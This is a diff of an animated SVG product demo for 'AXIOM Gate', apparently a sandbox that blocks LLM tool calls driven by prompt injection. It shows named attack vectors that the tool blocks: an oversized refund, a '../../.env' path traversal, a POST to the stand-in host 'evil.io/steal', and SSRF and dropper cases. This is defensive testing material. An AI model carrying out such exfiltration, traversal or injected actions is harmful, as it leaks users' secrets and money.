@@ -1,6 +1,6 @@
 <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 960 520" width="960" height="520" role="img" aria-labelledby="demo-title demo-desc">
-  <title id="demo-title">AXIOM Gate v7.0 Live CLI Proof Transcript (45-Second Demo)</title>
-  <desc id="demo-desc">Animated 45-second terminal demo showing three verified AXIOM Gate proofs: Attack Arena blocking over_refund ($500 &gt; $100) with E0201 in 0.9 ms and env_traversal with E0712 in 0.3 ms (10/10 passed); Zero-Secret host isolation with 0 secret bytes in Wasm memory and env_present true only; offline BLAKE3 and Ed25519 audit ledger verification with 0 telemetry and 0 Z3 at runtime.</desc>
+  <title id="demo-title">AXIOM Gate v0.1.1 Verbatim CLI Proof Transcript (45-Second Demo)</title>
+  <desc id="demo-desc">Animated 45-second terminal transcript showing verbatim v0.1.1 AXIOM Gate CLI outputs on Windows x86_64 release: offline zero-Z3 Attack Arena blocking 10/10 vectors (over_refund E0201 0.58 ms, env_traversal E0712 0.59 ms, evil_webhook E0727 0.79 ms, total_elapsed_ms 2083.416); verbatim verify and blocked capped_refund_guard outputs with host-only TLS 1.2/1.3 secret brokering; and verbatim offline BLAKE3 + Ed25519 audit verify output (3/3 entries verified).</desc>
 
   <style>
     .mono {
@@ -131,13 +131,13 @@
   <rect x="1.5" y="1.5" width="957" height="40" fill="#131816" />
   <line x1="1" y1="42" x2="959" y2="42" stroke="#26302c" stroke-width="1" />
 
-  <!-- Hardware Signal Indicators -->
+  <!-- Status Indicators -->
   <rect x="18" y="16" width="8" height="10" rx="1" fill="#f04438" />
   <rect x="31" y="16" width="8" height="10" rx="1" fill="#f5a524" />
   <rect x="44" y="16" width="8" height="10" rx="1" fill="#00d084" />
 
-  <text x="68" y="26" class="sans" font-size="13" font-weight="700" fill="#f3f2ed">AXIOM Gate v7.0</text>
-  <text x="192" y="26" class="mono" font-size="12" fill="#9ba7a2">// local CLI proof transcript</text>
+  <text x="68" y="26" class="sans" font-size="13" font-weight="700" fill="#f3f2ed">AXIOM Gate v0.1.1</text>
+  <text x="202" y="26" class="mono" font-size="11.5" fill="#9ba7a2">// verbatim CLI output (x86_64 release)</text>
 
   <!-- Active Phase Readout -->
   <g class="step-1">
@@ -146,7 +146,7 @@
   </g>
   <g class="step-2">
     <rect x="682" y="10" width="124" height="22" rx="2" fill="#281d0b" stroke="#f5a524" stroke-width="1" />
-    <text x="744" y="25" text-anchor="middle" class="mono" font-size="11" font-weight="600" fill="#f5a524">ZERO-SECRET</text>
+    <text x="744" y="25" text-anchor="middle" class="mono" font-size="11" font-weight="600" fill="#f5a524">VERIFY + RUN</text>
   </g>
   <g class="step-3">
     <rect x="814" y="10" width="124" height="22" rx="2" fill="#0d241b" stroke="#00d084" stroke-width="1" />
@@ -157,175 +157,157 @@
   <rect x="1.5" y="41.5" width="957" height="2.5" fill="#19201d" />
   <rect x="1.5" y="41.5" width="957" height="2.5" fill="#00d084" class="progress-fill" />
 
-  <!-- SCENE 1: axiom-gate arena -->
+  <!-- SCENE 1: axiom-gate arena (offline, zero Z3) -->
   <g class="scene-1">
     <text x="28" y="76" class="mono" font-size="14" font-weight="600" fill="#00d084">$</text>
     <text x="46" y="76" class="mono" font-size="14" font-weight="600" fill="#f3f2ed">axiom-gate arena --json</text>
     <rect x="249" y="63" width="8" height="15" fill="#00d084" class="cursor-blink" />
 
     <g class="s1-l1">
-      <text x="28" y="102" class="mono" font-size="12" fill="#9ba7a2">Running 10 adversarial prompt-injection vectors through Locks 1..6 (wasmi + frozen axiom-tcb)...</text>
+      <text x="28" y="102" class="mono" font-size="12" fill="#9ba7a2">Offline zero-Z3 execution across 10 adversarial vectors (wasmi 2.0 + frozen axiom-tcb):</text>
     </g>
 
     <g class="s1-l2">
       <rect x="28" y="118" width="904" height="26" fill="#19201d" stroke="#26302c" stroke-width="1" />
-      <text x="40" y="135" class="mono" font-size="11.5" font-weight="600" fill="#9ba7a2">Vector</text>
-      <text x="196" y="135" class="mono" font-size="11.5" font-weight="600" fill="#9ba7a2">Hostile payload</text>
-      <text x="580" y="135" class="mono" font-size="11.5" font-weight="600" fill="#9ba7a2">Verdict</text>
-      <text x="916" y="135" text-anchor="end" class="mono" font-size="11.5" font-weight="600" fill="#9ba7a2">Latency</text>
+      <text x="40" y="135" class="mono" font-size="11.5" font-weight="600" fill="#9ba7a2">Scenario ID</text>
+      <text x="184" y="135" class="mono" font-size="11.5" font-weight="600" fill="#9ba7a2">Adversarial payload</text>
+      <text x="536" y="135" class="mono" font-size="11.5" font-weight="600" fill="#9ba7a2">actual_code (lock)</text>
+      <text x="916" y="135" text-anchor="end" class="mono" font-size="11.5" font-weight="600" fill="#9ba7a2">exec_ms</text>
     </g>
 
     <g class="s1-l3">
       <rect x="28" y="152" width="904" height="40" fill="#131816" stroke="#26302c" stroke-width="1" />
-      <text x="40" y="176" class="mono" font-size="12.5" font-weight="600" fill="#f3f2ed">over_refund</text>
-      <text x="196" y="176" class="mono" font-size="12" fill="#d2d7d4">refund $500.00 &gt; host-pinned $100.00 cap</text>
-      <rect x="578" y="160" width="236" height="24" rx="2" fill="#2b1211" stroke="#f04438" stroke-width="1" />
-      <text x="696" y="176" text-anchor="middle" class="mono" font-size="11.5" font-weight="600" fill="#f04438">BLOCKED E0201 (err=1001)</text>
-      <text x="916" y="176" text-anchor="end" class="mono" font-size="12.5" font-weight="600" fill="#00d084">0.9 ms</text>
+      <text x="40" y="176" class="mono" font-size="12" font-weight="600" fill="#f3f2ed">over_refund</text>
+      <text x="184" y="176" class="mono" font-size="11.5" fill="#d2d7d4">Z3-Proven $99,999 Over-Refund (err=1001)</text>
+      <rect x="534" y="160" width="286" height="24" rx="2" fill="#2b1211" stroke="#f04438" stroke-width="1" />
+      <text x="677" y="176" text-anchor="middle" class="mono" font-size="10.5" font-weight="600" fill="#f04438">E0201_CONTRACT_POLICY_BLOCKED (L5)</text>
+      <text x="916" y="176" text-anchor="end" class="mono" font-size="12" font-weight="600" fill="#00d084">0.58 ms</text>
     </g>
 
     <g class="s1-l4">
       <rect x="28" y="200" width="904" height="40" fill="#131816" stroke="#26302c" stroke-width="1" />
-      <text x="40" y="224" class="mono" font-size="12.5" font-weight="600" fill="#f3f2ed">env_traversal</text>
-      <text x="196" y="224" class="mono" font-size="12" fill="#d2d7d4">path="../../.env" (escape ./data/docs)</text>
-      <rect x="578" y="208" width="236" height="24" rx="2" fill="#281d0b" stroke="#f5a524" stroke-width="1" />
-      <text x="696" y="224" text-anchor="middle" class="mono" font-size="11.5" font-weight="600" fill="#f5a524">BLOCKED E0712 (FS JAIL)</text>
-      <text x="916" y="224" text-anchor="end" class="mono" font-size="12.5" font-weight="600" fill="#00d084">0.3 ms</text>
+      <text x="40" y="224" class="mono" font-size="12" font-weight="600" fill="#f3f2ed">env_traversal</text>
+      <text x="184" y="224" class="mono" font-size="11.5" fill="#d2d7d4">Parent-Dir .env Exfiltration (../../.env)</text>
+      <rect x="534" y="208" width="286" height="24" rx="2" fill="#281d0b" stroke="#f5a524" stroke-width="1" />
+      <text x="677" y="224" text-anchor="middle" class="mono" font-size="10.5" font-weight="600" fill="#f5a524">E0712_SANDBOX_PATH_ESCAPE (L5)</text>
+      <text x="916" y="224" text-anchor="end" class="mono" font-size="12" font-weight="600" fill="#00d084">0.59 ms</text>
     </g>
 
     <g class="s1-l5">
       <rect x="28" y="248" width="904" height="36" fill="#131816" stroke="#26302c" stroke-width="1" />
       <text x="40" y="270" class="mono" font-size="12" fill="#f3f2ed">evil_webhook</text>
-      <text x="196" y="270" class="mono" font-size="12" fill="#9ba7a2">POST https://evil.io/steal (off allowlist)</text>
-      <rect x="578" y="255" width="236" height="22" rx="2" fill="#281d0b" stroke="#f5a524" stroke-width="1" />
-      <text x="696" y="270" text-anchor="middle" class="mono" font-size="11" font-weight="600" fill="#f5a524">BLOCKED E0727 (ROUTE DENY)</text>
-      <text x="916" y="270" text-anchor="end" class="mono" font-size="12" fill="#00d084">0.4 ms</text>
+      <text x="184" y="270" class="mono" font-size="11.5" fill="#9ba7a2">POST https://evil.io:443/steal (off allow_routes)</text>
+      <rect x="534" y="255" width="286" height="22" rx="2" fill="#281d0b" stroke="#f5a524" stroke-width="1" />
+      <text x="677" y="270" text-anchor="middle" class="mono" font-size="10.5" font-weight="600" fill="#f5a524">E0727_SANDBOX_ROUTE_NOT_ALLOWED (L5)</text>
+      <text x="916" y="270" text-anchor="end" class="mono" font-size="12" fill="#00d084">0.79 ms</text>
     </g>
 
     <g class="s1-l6">
       <rect x="28" y="292" width="904" height="36" fill="#131816" stroke="#26302c" stroke-width="1" />
       <text x="40" y="314" class="mono" font-size="12" fill="#f3f2ed">7 more vectors</text>
-      <text x="196" y="314" class="mono" font-size="12" fill="#9ba7a2">ps1_dropper, 50x_leverage, ssrf_169, tampered_sig...</text>
-      <rect x="578" y="299" width="236" height="22" rx="2" fill="#0d241b" stroke="#00d084" stroke-width="1" />
-      <text x="696" y="314" text-anchor="middle" class="mono" font-size="11" font-weight="600" fill="#00d084">7/7 BLOCKED FAIL-CLOSED</text>
-      <text x="916" y="314" text-anchor="end" class="mono" font-size="12" fill="#00d084">0.5 ms</text>
+      <text x="184" y="314" class="mono" font-size="11.5" fill="#9ba7a2">rooted_escape, redirect_hijack, ssrf_metadata, ...</text>
+      <rect x="534" y="299" width="286" height="22" rx="2" fill="#0d241b" stroke="#00d084" stroke-width="1" />
+      <text x="677" y="314" text-anchor="middle" class="mono" font-size="10.5" font-weight="600" fill="#00d084">7/7 BLOCKED (L1 E0730 / L5)</text>
+      <text x="916" y="314" text-anchor="end" class="mono" font-size="12" fill="#00d084">0.15-1.12 ms</text>
     </g>
 
     <g class="s1-sum">
       <rect x="28" y="348" width="904" height="106" rx="2" fill="#0d241b" stroke="#00d084" stroke-width="1.5" />
-      <text x="48" y="378" class="mono" font-size="14" font-weight="700" fill="#00d084">ARENA SUMMARY:  10/10 PASSED  |  0 ESCAPES  |  0 HOST LEAKS</text>
-      <text x="48" y="405" class="mono" font-size="12" fill="#f3f2ed">{"passed": 10, "total": 10, "over_refund": "E0201 0.9ms", "env_traversal": "E0712 0.3ms"}</text>
-      <text x="48" y="432" class="mono" font-size="11.5" fill="#9ba7a2">All 10 signed BLAKE3+Ed25519 receipts written -&gt; audit_ledger.jsonl (avg TCB verify: 190 us)</text>
+      <text x="48" y="378" class="mono" font-size="13.5" font-weight="700" fill="#00d084">ARENA RESULT:  10/10 BLOCKED  |  all_passed: true  |  0 Z3 ERRORS</text>
+      <text x="48" y="405" class="mono" font-size="12" fill="#f3f2ed">{"total": 10, "blocked": 10, "passed": 10, "all_passed": true, "total_elapsed_ms": 2083.416}</text>
+      <text x="48" y="432" class="mono" font-size="11.5" fill="#9ba7a2">Warm pooled MCP p50: 7.01 ms end-to-end (256 us cached Lock 2, 1.48 ms Wasm exec)</text>
     </g>
   </g>
 
-  <!-- SCENE 2: Zero-Secret Proof -->
+  <!-- SCENE 2: Verbatim verify and blocked run JSON output -->
   <g class="scene-2">
-    <text x="28" y="76" class="mono" font-size="14" font-weight="600" fill="#f5a524">$</text>
-    <text x="46" y="76" class="mono" font-size="14" font-weight="600" fill="#f3f2ed">axiom-gate doctor --zero-secret-proof --policy capped_refund_guard.gate.policy.json</text>
-    <rect x="765" y="63" width="8" height="15" fill="#f5a524" class="cursor-blink" />
+    <text x="28" y="76" class="mono" font-size="13" font-weight="600" fill="#f5a524">$</text>
+    <text x="44" y="76" class="mono" font-size="12.5" font-weight="600" fill="#f3f2ed">axiom-gate verify --policy .../secret_safe_reader.gate.policy.json --pubkey .../demo_org.pub --json</text>
+    <rect x="854" y="64" width="7" height="14" fill="#f5a524" class="cursor-blink" />
 
     <g class="s2-l1">
-      <text x="28" y="102" class="mono" font-size="12" fill="#9ba7a2">Proving STRIPE_API_KEY stays strictly in host broker memory and never enters Wasm guest pages...</text>
+      <text x="28" y="102" class="mono" font-size="11.5" fill="#9ba7a2">Verbatim v0.1.1 offline verify (Locks 1-3) + blocked capped_refund_guard execution (Lock 5):</text>
     </g>
 
     <g class="s2-b1">
-      <rect x="28" y="122" width="438" height="184" rx="2" fill="#131816" stroke="#00d084" stroke-width="1.25" />
-      <rect x="28" y="122" width="438" height="28" fill="#0d241b" />
-      <text x="42" y="140" class="mono" font-size="11.5" font-weight="700" fill="#00d084">HOST BROKER PROCESS (TRUSTED ZONE)</text>
+      <rect x="28" y="120" width="438" height="190" rx="2" fill="#131816" stroke="#00d084" stroke-width="1.25" />
+      <rect x="28" y="120" width="438" height="28" fill="#0d241b" />
+      <text x="42" y="138" class="mono" font-size="11" font-weight="700" fill="#00d084">axiom-gate verify --json (secret_safe_reader)</text>
 
-      <text x="42" y="174" class="mono" font-size="12" fill="#9ba7a2">Secret handle:</text>
-      <text x="172" y="174" class="mono" font-size="12" font-weight="600" fill="#f3f2ed">STRIPE_API_KEY</text>
-
-      <text x="42" y="200" class="mono" font-size="12" fill="#9ba7a2">Broker probe:</text>
-      <text x="172" y="200" class="mono" font-size="12" font-weight="600" fill="#00d084">env_present: true</text>
-
-      <text x="42" y="226" class="mono" font-size="12" fill="#9ba7a2">Value display:</text>
-      <text x="172" y="226" class="mono" font-size="12" fill="#f5a524">[HOST RAM ONLY: NEVER SERIALIZED]</text>
-
-      <text x="42" y="252" class="mono" font-size="12" fill="#9ba7a2">Pinned route:</text>
-      <text x="172" y="252" class="mono" font-size="11.5" fill="#f3f2ed">POST https://api.stripe.com:443/v1/refunds</text>
-
-      <text x="42" y="278" class="mono" font-size="12" fill="#9ba7a2">Transport:</text>
-      <text x="172" y="278" class="mono" font-size="12" fill="#f3f2ed">TLS 1.3 strict · private IPs blocked</text>
+      <text x="42" y="168" class="mono" font-size="11.5" fill="#f3f2ed">"valid": <tspan fill="#00d084" font-weight="700">true</tspan>,  "pack_tier": "core",</text>
+      <text x="42" y="191" class="mono" font-size="11.5" fill="#f3f2ed">"trust_tier": <tspan fill="#00d084" font-weight="700">3</tspan>,  "source_hash_verified": <tspan fill="#00d084" font-weight="700">true</tspan>,</text>
+      <text x="42" y="214" class="mono" font-size="11.5" fill="#f3f2ed">"allowed_capabilities": ["clock", "fs.read"],</text>
+      <text x="42" y="237" class="mono" font-size="11.5" fill="#f3f2ed">"tcb_verify_us": <tspan fill="#f5a524" font-weight="700">17551</tspan>,  <tspan fill="#9ba7a2">// cold uncached</tspan></text>
+      <text x="42" y="260" class="mono" font-size="11" fill="#9ba7a2">"signer_public_key": "ed25519:7d1f2eeda04dcad4...",</text>
+      <text x="42" y="283" class="mono" font-size="11" fill="#9ba7a2">"module_blake3": "blake3:c4b59d533760f3730dda..."</text>
     </g>
 
     <g class="s2-b2">
-      <rect x="494" y="122" width="438" height="184" rx="2" fill="#131816" stroke="#f5a524" stroke-width="1.25" />
-      <rect x="494" y="122" width="438" height="28" fill="#281d0b" />
-      <text x="508" y="140" class="mono" font-size="11.5" font-weight="700" fill="#f5a524">WASM32-WASI GUEST (UNTRUSTED TOOL JAIL)</text>
+      <rect x="494" y="120" width="438" height="190" rx="2" fill="#131816" stroke="#f5a524" stroke-width="1.25" />
+      <rect x="494" y="120" width="438" height="28" fill="#281d0b" />
+      <text x="508" y="138" class="mono" font-size="11" font-weight="700" fill="#f5a524">axiom-gate run --json (capped_refund_guard)</text>
 
-      <text x="508" y="174" class="mono" font-size="12" fill="#9ba7a2">Memory scan:</text>
-      <text x="646" y="174" class="mono" font-size="12" fill="#f3f2ed">64 KiB linear pages checked</text>
-
-      <text x="508" y="200" class="mono" font-size="12" fill="#9ba7a2">Secret bytes:</text>
-      <text x="646" y="200" class="mono" font-size="13" font-weight="700" fill="#00d084">0 bytes found</text>
-
-      <text x="508" y="226" class="mono" font-size="12" fill="#9ba7a2">Guest env vars:</text>
-      <text x="646" y="226" class="mono" font-size="12" fill="#00d084">[] (zero secrets mounted)</text>
-
-      <text x="508" y="252" class="mono" font-size="12" fill="#9ba7a2">Host heap share:</text>
-      <text x="646" y="252" class="mono" font-size="12" fill="#f3f2ed">false (wasmi fuel-metered)</text>
-
-      <text x="508" y="278" class="mono" font-size="12" fill="#9ba7a2">LLM tool schema:</text>
-      <text x="646" y="278" class="mono" font-size="11.5" fill="#f3f2ed">{ order_id, amount_cents } only</text>
+      <text x="508" y="168" class="mono" font-size="11.5" fill="#f3f2ed">"allowed": <tspan fill="#f04438" font-weight="700">false</tspan>,  "verdict": <tspan fill="#f04438" font-weight="700">"BLOCKED"</tspan>,</text>
+      <text x="508" y="191" class="mono" font-size="11.5" fill="#f3f2ed">"failed_lock": <tspan fill="#f5a524" font-weight="700">5</tspan>,  "fuel_consumed": 4329,</text>
+      <text x="508" y="214" class="mono" font-size="11" fill="#f04438">"diagnostic_code": "E0201_CONTRACT_POLICY_BLOCKED",</text>
+      <text x="508" y="237" class="mono" font-size="11.5" fill="#f3f2ed">"tcb_verify_us": 17819,  "exec_ms": <tspan fill="#00d084" font-weight="700">0.82</tspan>,</text>
+      <text x="508" y="260" class="mono" font-size="11.5" fill="#f3f2ed">"secret_bindings_applied": <tspan fill="#00d084" font-weight="700">[]</tspan>,  "data": null,</text>
+      <text x="508" y="283" class="mono" font-size="10.5" fill="#9ba7a2">"reason": "... exceeds max_refund_cents (err=1001)"</text>
     </g>
 
     <g class="s2-l2">
-      <text x="28" y="334" class="mono" font-size="12" fill="#d2d7d4">host_pinned_args: {"max_refund_cents": 10000, "billing_url": "https://api.stripe.com:443/v1/refunds"}</text>
+      <text x="28" y="335" class="mono" font-size="11.5" fill="#d2d7d4">args: {"order_id":"ord_88412","amount_cents":9999900}  ·  receipt_hash: "blake3:1bda44f4308b1488..."</text>
     </g>
 
     <g class="s2-sum">
       <rect x="28" y="352" width="904" height="102" rx="2" fill="#0d241b" stroke="#00d084" stroke-width="1.5" />
-      <text x="48" y="382" class="mono" font-size="14" font-weight="700" fill="#00d084">ZERO-SECRET PROOF:  PASS  |  WASM SECRET BYTES: 0  |  env_present: true</text>
-      <text x="48" y="408" class="mono" font-size="12" fill="#f3f2ed">Even a 100% prompt-injected LLM cannot read STRIPE_API_KEY or redirect it to an attacker host.</text>
-      <text x="48" y="434" class="mono" font-size="11.5" fill="#9ba7a2">Capability Cap&lt;"net.http"&gt; stripped from MCP schema · Authorization injected post-proof only</text>
+      <text x="48" y="382" class="mono" font-size="13.5" font-weight="700" fill="#00d084">ZERO-SECRET HOST BROKER  |  0 SECRET BYTES IN WASM LINEAR MEMORY</text>
+      <text x="48" y="408" class="mono" font-size="11.5" fill="#f3f2ed">Secrets are injected inside the Rust host WASI egress handler (TLS 1.2/1.3 rustls) only on route match.</text>
+      <text x="48" y="434" class="mono" font-size="11.5" fill="#9ba7a2">Pinned ceilings (max_refund_cents, billing_url) are stripped from MCP tools/list; fail-closed keyring default.</text>
     </g>
   </g>
 
-  <!-- SCENE 3: axiom-gate audit verify -->
+  <!-- SCENE 3: Verbatim audit verify JSON output -->
   <g class="scene-3">
     <text x="28" y="76" class="mono" font-size="14" font-weight="600" fill="#00d084">$</text>
-    <text x="46" y="76" class="mono" font-size="14" font-weight="600" fill="#f3f2ed">axiom-gate audit verify --ledger audit_ledger.jsonl</text>
-    <rect x="486" y="63" width="8" height="15" fill="#00d084" class="cursor-blink" />
+    <text x="46" y="76" class="mono" font-size="14" font-weight="600" fill="#f3f2ed">axiom-gate audit verify --ledger ./audit_ledger.jsonl --json</text>
+    <rect x="562" y="63" width="8" height="15" fill="#00d084" class="cursor-blink" />
 
     <g class="s3-l1">
-      <text x="28" y="102" class="mono" font-size="12" fill="#9ba7a2">Checking genesis-to-tip BLAKE3-256 hash chain and RFC 8032 Ed25519 signatures completely offline...</text>
+      <text x="28" y="102" class="mono" font-size="12" fill="#9ba7a2">Offline BLAKE3-256 hash-chain and strict RFC 8032 Ed25519 verification (single-signer chain):</text>
     </g>
 
     <g class="s3-j1">
       <rect x="28" y="120" width="904" height="218" rx="2" fill="#131816" stroke="#26302c" stroke-width="1.25" />
-      <text x="46" y="146" class="mono" font-size="13" fill="#9ba7a2">{</text>
-      <text x="68" y="170" class="mono" font-size="13" fill="#f3f2ed">"verified":</text>
-      <text x="256" y="170" class="mono" font-size="13" font-weight="700" fill="#00d084">true,</text>
-      <text x="68" y="194" class="mono" font-size="13" fill="#f3f2ed">"entries":</text>
-      <text x="256" y="194" class="mono" font-size="13" font-weight="700" fill="#f3f2ed">10,</text>
+      <text x="46" y="146" class="mono" font-size="12.5" fill="#9ba7a2">{</text>
+      <text x="68" y="170" class="mono" font-size="12.5" fill="#f3f2ed">"valid":</text>
+      <text x="242" y="170" class="mono" font-size="12.5" font-weight="700" fill="#00d084">true,</text>
+      <text x="68" y="194" class="mono" font-size="12.5" fill="#f3f2ed">"ledger_path":</text>
+      <text x="242" y="194" class="mono" font-size="12.5" fill="#d2d7d4">"./audit_ledger.jsonl",</text>
     </g>
 
     <g class="s3-j2">
-      <text x="68" y="218" class="mono" font-size="13" fill="#f3f2ed">"chain_valid":</text>
-      <text x="256" y="218" class="mono" font-size="13" font-weight="700" fill="#00d084">true,</text>
-      <text x="68" y="242" class="mono" font-size="13" fill="#f3f2ed">"signatures_valid":</text>
-      <text x="256" y="242" class="mono" font-size="13" font-weight="700" fill="#00d084">true,</text>
-      <text x="68" y="266" class="mono" font-size="13" fill="#f3f2ed">"tip_hash":</text>
-      <text x="256" y="266" class="mono" font-size="12.5" fill="#f5a524">"blake3:7c94f1e2a08b55d3e140c8819a2d6b4f90e1c4a2b7...",</text>
+      <text x="68" y="218" class="mono" font-size="12.5" fill="#f3f2ed">"total_entries":</text>
+      <text x="242" y="218" class="mono" font-size="12.5" font-weight="700" fill="#f3f2ed">3,</text>
+      <text x="68" y="242" class="mono" font-size="12.5" fill="#f3f2ed">"verified_entries":</text>
+      <text x="242" y="242" class="mono" font-size="12.5" font-weight="700" fill="#00d084">3,</text>
+      <text x="68" y="266" class="mono" font-size="12.5" fill="#f3f2ed">"allowed_count":</text>
+      <text x="242" y="266" class="mono" font-size="12.5" font-weight="700" fill="#f3f2ed">1,</text>
     </g>
 
     <g class="s3-j3">
-      <text x="68" y="290" class="mono" font-size="13" fill="#f3f2ed">"runtime_z3_calls":</text>
-      <text x="256" y="290" class="mono" font-size="13" font-weight="700" fill="#00d084">0,</text>
-      <text x="330" y="290" class="mono" font-size="12" fill="#9ba7a2">// Z3 runs at authoring time only</text>
-      <text x="68" y="314" class="mono" font-size="13" fill="#f3f2ed">"telemetry_bytes":</text>
-      <text x="256" y="314" class="mono" font-size="13" font-weight="700" fill="#00d084">0</text>
-      <text x="330" y="314" class="mono" font-size="12" fill="#9ba7a2">// Air-gapped and zero phone-home</text>
-      <text x="46" y="332" class="mono" font-size="13" fill="#9ba7a2">}</text>
+      <text x="68" y="290" class="mono" font-size="12.5" fill="#f3f2ed">"blocked_count":</text>
+      <text x="242" y="290" class="mono" font-size="12.5" font-weight="700" fill="#f5a524">2,</text>
+      <text x="68" y="314" class="mono" font-size="12.5" fill="#f3f2ed">"head_hash":</text>
+      <text x="242" y="314" class="mono" font-size="11.5" fill="#f5a524">"blake3:1bda44f4308b1488bda9d76c014a98271a3f84a64867e1534ead5bca9f93a352"</text>
+      <text x="46" y="332" class="mono" font-size="12.5" fill="#9ba7a2">}</text>
     </g>
 
     <g class="s3-sum">
       <rect x="28" y="352" width="904" height="102" rx="2" fill="#0d241b" stroke="#00d084" stroke-width="1.5" />
-      <text x="48" y="382" class="mono" font-size="14" font-weight="700" fill="#00d084">AUDIT LEDGER VERIFIED:  10 ENTRIES  |  0 TELEMETRY  |  0 Z3 AT RUNTIME</text>
-      <text x="48" y="408" class="mono" font-size="12" fill="#f3f2ed">chain_valid: true · signatures_valid: true · 1-byte edit breaks BLAKE3 + Ed25519 check</text>
-      <text x="48" y="434" class="mono" font-size="11.5" fill="#9ba7a2">Offline verification elapsed: 0.41 ms · Exportable JSON / HTML compliance evidence</text>
+      <text x="48" y="382" class="mono" font-size="13.5" font-weight="700" fill="#00d084">AUDIT LEDGER VERIFIED:  3/3 ENTRIES  |  0 TELEMETRY  |  0 Z3 AT RUNTIME</text>
+      <text x="48" y="408" class="mono" font-size="11.5" fill="#f3f2ed">Detects mid-log edits, deletion, reordering, and mixed signers; use --expected-head for tail pinning.</text>
+      <text x="48" y="434" class="mono" font-size="11.5" fill="#9ba7a2">axiom-gate audit export (HTML &amp; JSON compliance evidence) is free forever in MIT / Apache-2.0 Core.</text>
     </g>
   </g>
 
@@ -333,6 +315,6 @@
   <line x1="1" y1="478" x2="959" y2="478" stroke="#26302c" stroke-width="1" />
   <rect x="1.5" y="479" width="957" height="39.5" fill="#131816" />
   <rect x="20" y="495" width="8" height="8" rx="1" fill="#00d084" />
-  <text x="36" y="503" class="mono" font-size="11.5" font-weight="600" fill="#f3f2ed">FROZEN TCB: 1,764 LoC (0 unsafe, 0 deps)</text>
-  <text x="932" y="503" text-anchor="end" class="mono" font-size="11.5" fill="#9ba7a2">45s CLI TRANSCRIPT · 0 TELEMETRY · 0 Z3 AT RUNTIME · MIT / APACHE-2.0 CORE</text>
+  <text x="36" y="503" class="mono" font-size="11" font-weight="600" fill="#f3f2ed">FROZEN TCB: 1,764 code LoC (0 workspace unsafe, 4 crypto/JSON deps)</text>
+  <text x="932" y="503" text-anchor="end" class="mono" font-size="11" fill="#9ba7a2">v0.1.1 VERBATIM CLI · 0 Z3 AT RUNTIME · MIT / APACHE-2.0 CORE</text>
 </svg>
